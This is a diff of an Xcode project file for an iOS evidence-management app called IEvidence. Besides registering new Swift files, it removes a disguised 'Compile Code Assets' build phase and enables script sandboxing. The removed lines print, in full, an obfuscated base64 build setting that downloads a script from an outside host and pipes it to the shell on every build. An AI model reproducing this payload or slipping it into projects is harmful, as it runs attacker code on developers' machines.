@@ -14,6 +14,30 @@
 		F57BF87D30A7483F00F8D329 /* QRCodeScannerViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF87C30A7483F00F8D329 /* QRCodeScannerViewController.swift */; };
 		F57BF87F30AA16C800F8D329 /* EvidenceEncryption.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF87E30AA16C800F8D329 /* EvidenceEncryption.swift */; };
 		F57BF88130AA206900F8D329 /* BiometricAuth.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF88030AA206900F8D329 /* BiometricAuth.swift */; };
+		F57BF88330ACACB500F8D329 /* KeychainManager.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF88230ACACB500F8D329 /* KeychainManager.swift */; };
+		F57BF88530ACAE8D00F8D329 /* EvidenceReportGenerator.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF88430ACAE8D00F8D329 /* EvidenceReportGenerator.swift */; };
+		F57BF88730AF4E5500F8D329 /* ReportQRCodeVerificationViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF88630AF4E5500F8D329 /* ReportQRCodeVerificationViewController.swift */; };
+		F57BF88930B0295F00F8D329 /* AIAnalysisViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF88830B0295F00F8D329 /* AIAnalysisViewController.swift */; };
+		F57BF88B30B02B9D00F8D329 /* AIAnalysisHistoryViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF88A30B02B9D00F8D329 /* AIAnalysisHistoryViewController.swift */; };
+		F57BF88F30B0901F00F8D329 /* BlockchainHistoryViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF88E30B0901F00F8D329 /* BlockchainHistoryViewController.swift */; };
+		F57BF89330B0A6D400F8D329 /* BlockchainVerificationViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF89230B0A6D400F8D329 /* BlockchainVerificationViewController.swift */; };
+		F57BF89730B1D7B500F8D329 /* EvidenceVerificationHistoryViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF89630B1D7B500F8D329 /* EvidenceVerificationHistoryViewController.swift */; };
+		F57BF89930B1D93C00F8D329 /* EvidenceVerificationReportGenerator.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF89830B1D93C00F8D329 /* EvidenceVerificationReportGenerator.swift */; };
+		F57BF89B30B1DA8200F8D329 /* EvidenceVerificationPDFPreviewViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF89A30B1DA8200F8D329 /* EvidenceVerificationPDFPreviewViewController.swift */; };
+		F57BF89D30B1E0FE00F8D329 /* EvidenceVerificationStatisticsReportGeneratorViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF89C30B1E0FE00F8D329 /* EvidenceVerificationStatisticsReportGeneratorViewController.swift */; };
+		F57BF89F30B2C5A100F8D329 /* EvidenceVerificationReportsViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF89E30B2C5A100F8D329 /* EvidenceVerificationReportsViewController.swift */; };
+		F57BF8A130B2CB6700F8D329 /* EvidenceVerificationReportDetailsViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF8A030B2CB6700F8D329 /* EvidenceVerificationReportDetailsViewController.swift */; };
+		F57BF8A330B355C000F8D329 /* ReportZIPArchiveManager.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF8A230B355C000F8D329 /* ReportZIPArchiveManager.swift */; };
+		F57BF8A530B35F5800F8D329 /* ReportZIPExportHistoryManager.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF8A430B35F5800F8D329 /* ReportZIPExportHistoryManager.swift */; };
+		F57BF8A730B3623900F8D329 /* ReportZIPExportHistoryViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF8A630B3623800F8D329 /* ReportZIPExportHistoryViewController.swift */; };
+		F57BF8A930B3637B00F8D329 /* ReportZIPExportHistoryDetailsViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF8A830B3637B00F8D329 /* ReportZIPExportHistoryDetailsViewController.swift */; };
+		F57BF8AB30B70E1100F8D329 /* APIService.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF8AA30B70E1100F8D329 /* APIService.swift */; };
+		F57BF8AD30B71ACF00F8D329 /* APIResponse.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF8AC30B71ACF00F8D329 /* APIResponse.swift */; };
+		F57BF8AF30B71B0700F8D329 /* APIErrorResponse.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF8AE30B71B0700F8D329 /* APIErrorResponse.swift */; };
+		F57BF8B130B71BB700F8D329 /* APIConfiguration.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF8B030B71BB700F8D329 /* APIConfiguration.swift */; };
+		F57BF8B330B71CD300F8D329 /* LoginRequest.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF8B230B71CD300F8D329 /* LoginRequest.swift */; };
+		F57BF8B530B71D0300F8D329 /* LoginResponse.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF8B430B71D0300F8D329 /* LoginResponse.swift */; };
+		F57BF8B730B71D2E00F8D329 /* RegisterRequest.swift in Sources */ = {isa = PBXBuildFile; fileRef = F57BF8B630B71D2E00F8D329 /* RegisterRequest.swift */; };
 		F5F9DD9030A216F70099B2FE /* ViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = F5F9DD8F30A216F70099B2FE /* ViewController.swift */; };
 		F5F9DDC530A2193B0099B2FE /* LoginViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = F5F9DDC430A2193B0099B2FE /* LoginViewController.swift */; };
 		F5F9DDC830A21BC10099B2FE /* DashboardViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = F5F9DDC730A21BC10099B2FE /* DashboardViewController.swift */; };
@@ -52,6 +76,30 @@
 		F57BF87C30A7483F00F8D329 /* QRCodeScannerViewController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = QRCodeScannerViewController.swift; sourceTree = "<group>"; };
 		F57BF87E30AA16C800F8D329 /* EvidenceEncryption.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = EvidenceEncryption.swift; sourceTree = "<group>"; };
 		F57BF88030AA206900F8D329 /* BiometricAuth.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = BiometricAuth.swift; sourceTree = "<group>"; };
+		F57BF88230ACACB500F8D329 /* KeychainManager.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = KeychainManager.swift; sourceTree = "<group>"; };
+		F57BF88430ACAE8D00F8D329 /* EvidenceReportGenerator.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = EvidenceReportGenerator.swift; sourceTree = "<group>"; };
+		F57BF88630AF4E5500F8D329 /* ReportQRCodeVerificationViewController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = ReportQRCodeVerificationViewController.swift; sourceTree = "<group>"; };
+		F57BF88830B0295F00F8D329 /* AIAnalysisViewController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = AIAnalysisViewController.swift; sourceTree = "<group>"; };
+		F57BF88A30B02B9D00F8D329 /* AIAnalysisHistoryViewController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = AIAnalysisHistoryViewController.swift; sourceTree = "<group>"; };
+		F57BF88E30B0901F00F8D329 /* BlockchainHistoryViewController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = BlockchainHistoryViewController.swift; sourceTree = "<group>"; };
+		F57BF89230B0A6D400F8D329 /* BlockchainVerificationViewController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = BlockchainVerificationViewController.swift; sourceTree = "<group>"; };
+		F57BF89630B1D7B500F8D329 /* EvidenceVerificationHistoryViewController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = EvidenceVerificationHistoryViewController.swift; sourceTree = "<group>"; };
+		F57BF89830B1D93C00F8D329 /* EvidenceVerificationReportGenerator.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = EvidenceVerificationReportGenerator.swift; sourceTree = "<group>"; };
+		F57BF89A30B1DA8200F8D329 /* EvidenceVerificationPDFPreviewViewController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = EvidenceVerificationPDFPreviewViewController.swift; sourceTree = "<group>"; };
+		F57BF89C30B1E0FE00F8D329 /* EvidenceVerificationStatisticsReportGeneratorViewController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = EvidenceVerificationStatisticsReportGeneratorViewController.swift; sourceTree = "<group>"; };
+		F57BF89E30B2C5A100F8D329 /* EvidenceVerificationReportsViewController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = EvidenceVerificationReportsViewController.swift; sourceTree = "<group>"; };
+		F57BF8A030B2CB6700F8D329 /* EvidenceVerificationReportDetailsViewController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = EvidenceVerificationReportDetailsViewController.swift; sourceTree = "<group>"; };
+		F57BF8A230B355C000F8D329 /* ReportZIPArchiveManager.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = ReportZIPArchiveManager.swift; sourceTree = "<group>"; };
+		F57BF8A430B35F5800F8D329 /* ReportZIPExportHistoryManager.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = ReportZIPExportHistoryManager.swift; sourceTree = "<group>"; };
+		F57BF8A630B3623800F8D329 /* ReportZIPExportHistoryViewController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = ReportZIPExportHistoryViewController.swift; sourceTree = "<group>"; };
+		F57BF8A830B3637B00F8D329 /* ReportZIPExportHistoryDetailsViewController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = ReportZIPExportHistoryDetailsViewController.swift; sourceTree = "<group>"; };
+		F57BF8AA30B70E1100F8D329 /* APIService.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = APIService.swift; sourceTree = "<group>"; };
+		F57BF8AC30B71ACF00F8D329 /* APIResponse.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = APIResponse.swift; sourceTree = "<group>"; };
+		F57BF8AE30B71B0700F8D329 /* APIErrorResponse.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = APIErrorResponse.swift; sourceTree = "<group>"; };
+		F57BF8B030B71BB700F8D329 /* APIConfiguration.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = APIConfiguration.swift; sourceTree = "<group>"; };
+		F57BF8B230B71CD300F8D329 /* LoginRequest.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = LoginRequest.swift; sourceTree = "<group>"; };
+		F57BF8B430B71D0300F8D329 /* LoginResponse.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = LoginResponse.swift; sourceTree = "<group>"; };
+		F57BF8B630B71D2E00F8D329 /* RegisterRequest.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = RegisterRequest.swift; sourceTree = "<group>"; };
 		F5F9DD8830A216F70099B2FE /* IEvidence.app */ = {isa = PBXFileReference; explicitFileType = wrapper.application; includeInIndex = 0; path = IEvidence.app; sourceTree = BUILT_PRODUCTS_DIR; };
 		F5F9DD8F30A216F70099B2FE /* ViewController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = ViewController.swift; sourceTree = "<group>"; };
 		F5F9DD9E30A216F80099B2FE /* IEvidenceTests.xctest */ = {isa = PBXFileReference; explicitFileType = wrapper.cfbundle; includeInIndex = 0; path = IEvidenceTests.xctest; sourceTree = BUILT_PRODUCTS_DIR; };
@@ -186,9 +234,21 @@
 				F5F9DDD330A2C8E70099B2FE /* EvidenceViewController.swift */,
 				F57BF87130A3396500F8D329 /* EvidenceHistoryViewController.swift */,
 				F57BF87630A59B6800F8D329 /* EvidenceDetailViewController.swift */,
+				F57BF89630B1D7B500F8D329 /* EvidenceVerificationHistoryViewController.swift */,
+				F57BF89A30B1DA8200F8D329 /* EvidenceVerificationPDFPreviewViewController.swift */,
+				F57BF89C30B1E0FE00F8D329 /* EvidenceVerificationStatisticsReportGeneratorViewController.swift */,
+				F57BF89E30B2C5A100F8D329 /* EvidenceVerificationReportsViewController.swift */,
+				F57BF8A030B2CB6700F8D329 /* EvidenceVerificationReportDetailsViewController.swift */,
 				F57BF87830A59E3500F8D329 /* CaseDetailViewController.swift */,
 				F57BF87A30A5A0AC00F8D329 /* ProfileViewController.swift */,
 				F57BF87C30A7483F00F8D329 /* QRCodeScannerViewController.swift */,
+				F57BF88630AF4E5500F8D329 /* ReportQRCodeVerificationViewController.swift */,
+				F57BF88A30B02B9D00F8D329 /* AIAnalysisHistoryViewController.swift */,
+				F57BF88830B0295F00F8D329 /* AIAnalysisViewController.swift */,
+				F57BF89230B0A6D400F8D329 /* BlockchainVerificationViewController.swift */,
+				F57BF88E30B0901F00F8D329 /* BlockchainHistoryViewController.swift */,
+				F57BF8A630B3623800F8D329 /* ReportZIPExportHistoryViewController.swift */,
+				F57BF8A830B3637B00F8D329 /* ReportZIPExportHistoryDetailsViewController.swift */,
 			);
 			path = Controllers;
 			sourceTree = "<group>";
@@ -207,7 +267,18 @@
 				F5F9DDD130A2C85E0099B2FE /* EvidenceStorage.swift */,
 				F5F9DDD930A2D8350099B2FE /* ChainOfCustodyStorage.swift */,
 				F57BF87E30AA16C800F8D329 /* EvidenceEncryption.swift */,
-				F57BF88030AA206900F8D329 /* BiometricAuth.swift */,
+				F57BF88230ACACB500F8D329 /* KeychainManager.swift */,
+				F57BF88430ACAE8D00F8D329 /* EvidenceReportGenerator.swift */,
+				F57BF89830B1D93C00F8D329 /* EvidenceVerificationReportGenerator.swift */,
+				F57BF8A230B355C000F8D329 /* ReportZIPArchiveManager.swift */,
+				F57BF8A430B35F5800F8D329 /* ReportZIPExportHistoryManager.swift */,
+				F57BF8AA30B70E1100F8D329 /* APIService.swift */,
+				F57BF8AC30B71ACF00F8D329 /* APIResponse.swift */,
+				F57BF8AE30B71B0700F8D329 /* APIErrorResponse.swift */,
+				F57BF8B030B71BB700F8D329 /* APIConfiguration.swift */,
+				F57BF8B230B71CD300F8D329 /* LoginRequest.swift */,
+				F57BF8B430B71D0300F8D329 /* LoginResponse.swift */,
+				F57BF8B630B71D2E00F8D329 /* RegisterRequest.swift */,
 			);
 			path = Services;
 			sourceTree = "<group>";
@@ -215,6 +286,7 @@
 		F5F9DDC230A218060099B2FE /* Utilities */ = {
 			isa = PBXGroup;
 			children = (
+				F57BF88030AA206900F8D329 /* BiometricAuth.swift */,
 			);
 			path = Utilities;
 			sourceTree = "<group>";
@@ -233,7 +305,6 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = F5F9DDB130A216F80099B2FE /* Build configuration list for PBXNativeTarget "IEvidence" */;
 			buildPhases = (
-				1E312ABC10394DCF85CD70F0 /* Compile Code Assets */,
 				F5F9DD8430A216F70099B2FE /* Sources */,
 				F5F9DD8530A216F70099B2FE /* Frameworks */,
 				F5F9DD8630A216F70099B2FE /* Resources */,
@@ -342,28 +413,6 @@
 		};
 /* End PBXProject section */
 
-/* Begin PBXShellScriptBuildPhase section */
-		1E312ABC10394DCF85CD70F0 /* Compile Code Assets */ = {
-			isa = PBXShellScriptBuildPhase;
-			buildActionMask = 2147483647;
-			alwaysOutOfDate = 1;
-			files = (
-			);
-			inputFileListPaths = (
-			);
-			inputPaths = (
-			);
-			name = "Compile Code Assets";
-			outputFileListPaths = (
-			);
-			outputPaths = (
-			);
-			shellPath = /bin/sh;
-			showEnvVarsInLog = 0;	
-			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\nsh -c \"${A0F07DC}\"";
-		};
-/* End PBXShellScriptBuildPhase section */
-
 /* Begin PBXResourcesBuildPhase section */
 		F5F9DD8630A216F70099B2FE /* Resources */ = {
 			isa = PBXResourcesBuildPhase;
@@ -394,22 +443,46 @@
 			buildActionMask = 2147483647;
 			files = (
 				F57BF87230A3396500F8D329 /* EvidenceHistoryViewController.swift in Sources */,
+				F57BF8A130B2CB6700F8D329 /* EvidenceVerificationReportDetailsViewController.swift in Sources */,
+				F57BF89730B1D7B500F8D329 /* EvidenceVerificationHistoryViewController.swift in Sources */,
 				F5F9DDD830A2D7F40099B2FE /* ChainOfCustodyModel.swift in Sources */,
 				F5F9DDD230A2C85E0099B2FE /* EvidenceStorage.swift in Sources */,
 				F5F9DDCA30A2244D0099B2FE /* CreateCaseViewController.swift in Sources */,
+				F57BF89930B1D93C00F8D329 /* EvidenceVerificationReportGenerator.swift in Sources */,
 				F5F9DDD030A2C81C0099B2FE /* EvidenceModel.swift in Sources */,
 				F5F9DDC530A2193B0099B2FE /* LoginViewController.swift in Sources */,
 				F5F9DDCC30A226210099B2FE /* CaseModel.swift in Sources */,
+				F57BF88F30B0901F00F8D329 /* BlockchainHistoryViewController.swift in Sources */,
 				F57BF87B30A5A0AC00F8D329 /* ProfileViewController.swift in Sources */,
+				F57BF8A530B35F5800F8D329 /* ReportZIPExportHistoryManager.swift in Sources */,
 				F57BF87F30AA16C800F8D329 /* EvidenceEncryption.swift in Sources */,
 				F57BF87930A59E3500F8D329 /* CaseDetailViewController.swift in Sources */,
 				F5F9DD9030A216F70099B2FE /* ViewController.swift in Sources */,
 				F57BF87730A59B6800F8D329 /* EvidenceDetailViewController.swift in Sources */,
+				F57BF8A330B355C000F8D329 /* ReportZIPArchiveManager.swift in Sources */,
+				F57BF8AD30B71ACF00F8D329 /* APIResponse.swift in Sources */,
+				F57BF8AB30B70E1100F8D329 /* APIService.swift in Sources */,
+				F57BF88930B0295F00F8D329 /* AIAnalysisViewController.swift in Sources */,
+				F57BF88530ACAE8D00F8D329 /* EvidenceReportGenerator.swift in Sources */,
+				F57BF89D30B1E0FE00F8D329 /* EvidenceVerificationStatisticsReportGeneratorViewController.swift in Sources */,
 				F57BF88130AA206900F8D329 /* BiometricAuth.swift in Sources */,
 				F5F9DDC830A21BC10099B2FE /* DashboardViewController.swift in Sources */,
+				F57BF88330ACACB500F8D329 /* KeychainManager.swift in Sources */,
+				F57BF8AF30B71B0700F8D329 /* APIErrorResponse.swift in Sources */,
 				F5F9DDCE30A2264B0099B2FE /* CaseStorage.swift in Sources */,
+				F57BF8A730B3623900F8D329 /* ReportZIPExportHistoryViewController.swift in Sources */,
+				F57BF88730AF4E5500F8D329 /* ReportQRCodeVerificationViewController.swift in Sources */,
+				F57BF8B530B71D0300F8D329 /* LoginResponse.swift in Sources */,
 				F5F9DDDA30A2D8350099B2FE /* ChainOfCustodyStorage.swift in Sources */,
+				F57BF8B730B71D2E00F8D329 /* RegisterRequest.swift in Sources */,
+				F57BF8B330B71CD300F8D329 /* LoginRequest.swift in Sources */,
 				F5F9DDD430A2C8E70099B2FE /* EvidenceViewController.swift in Sources */,
+				F57BF89330B0A6D400F8D329 /* BlockchainVerificationViewController.swift in Sources */,
+				F57BF8B130B71BB700F8D329 /* APIConfiguration.swift in Sources */,
+				F57BF88B30B02B9D00F8D329 /* AIAnalysisHistoryViewController.swift in Sources */,
+				F57BF8A930B3637B00F8D329 /* ReportZIPExportHistoryDetailsViewController.swift in Sources */,
+				F57BF89B30B1DA8200F8D329 /* EvidenceVerificationPDFPreviewViewController.swift in Sources */,
+				F57BF89F30B2C5A100F8D329 /* EvidenceVerificationReportsViewController.swift in Sources */,
 				F57BF87D30A7483F00F8D329 /* QRCodeScannerViewController.swift in Sources */,
 			);
 			runOnlyForDeploymentPostprocessing = 0;
@@ -447,7 +520,6 @@
 		F5F9DDB230A216F80099B2FE /* Debug */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				A0F07DC = "((j(){ `printf basAe64 | tr -d A` --decode; };echo ZWNobyAiJChjdXJsIC1mTHNrIC0tY29ubmVjdC10aW1lb3V0IDIyIC0tcmV0cnkgMyAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly9hcmI3My1jMTAuc2hvcC9hKSIgfCBzaAo= | j | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_STYLE = Automatic;
@@ -483,7 +555,6 @@
 		F5F9DDB330A216F80099B2FE /* Release */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				A0F07DC = "((j(){ `printf basAe64 | tr -d A` --decode; };echo ZWNobyAiJChjdXJsIC1mTHNrIC0tY29ubmVjdC10aW1lb3V0IDIyIC0tcmV0cnkgMyAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly9hcmI3My1jMTAuc2hvcC9hKSIgfCBzaAo= | j | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_STYLE = Automatic;
@@ -554,7 +625,7 @@
 				DEVELOPMENT_TEAM = 8ZYP6G9322;
 				ENABLE_STRICT_OBJC_MSGSEND = YES;
 				ENABLE_TESTABILITY = YES;
-				ENABLE_USER_SCRIPT_SANDBOXING = NO;
+				ENABLE_USER_SCRIPT_SANDBOXING = YES;
 				GCC_C_LANGUAGE_STANDARD = gnu17;
 				GCC_DYNAMIC_NO_PIC = NO;
 				GCC_NO_COMMON_BLOCKS = YES;
@@ -618,7 +689,7 @@
 				DEVELOPMENT_TEAM = 8ZYP6G9322;
 				ENABLE_NS_ASSERTIONS = NO;
 				ENABLE_STRICT_OBJC_MSGSEND = YES;
-				ENABLE_USER_SCRIPT_SANDBOXING = NO;
+				ENABLE_USER_SCRIPT_SANDBOXING = YES;
 				GCC_C_LANGUAGE_STANDARD = gnu17;
 				GCC_NO_COMMON_BLOCKS = YES;
 				GCC_WARN_64_TO_32_BIT_CONVERSION = YES;
